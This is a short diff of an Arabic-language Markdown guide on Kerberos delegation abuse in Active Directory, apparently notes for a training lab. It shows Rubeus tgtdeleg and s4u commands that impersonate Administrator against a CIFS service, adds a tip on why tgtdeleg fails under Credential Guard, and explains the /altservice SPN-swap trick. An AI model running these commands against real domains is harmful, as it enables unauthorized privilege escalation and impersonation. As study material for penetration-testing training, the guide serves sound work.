@@ -300,6 +300,8 @@ Rubeus.exe tgtdeleg /nowrap
 Rubeus.exe s4u /ticket:<TGT from tgtdeleg> /impersonateuser:Administrator /msdsspn:"CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL" /ptt
 ```
 
+> 🔗 **`tgtdeleg` فشل؟** غالبًا بسبب Credential Guard. السبب والبدائل في [AD-Credential-Dumping](AD-Credential-Dumping.md) قسم 3️⃣.
+
 ## 2.4 الحيلة الكبيرة: `/altservice` (الـ SPN مش متشفّر)
 
 📌 **الفكرة:** اسم الخدمة (`sname`) جوه الـ TGS **برّه الجزء المتشفّر** ← تقدر تطلب تذكرة لخدمة مسموحة (زي `TIME`) وتغيّر اسمها لأي خدمة تانية **على نفس الجهاز** (كلهم متشفرين بنفس مفتاح حساب الجهاز).
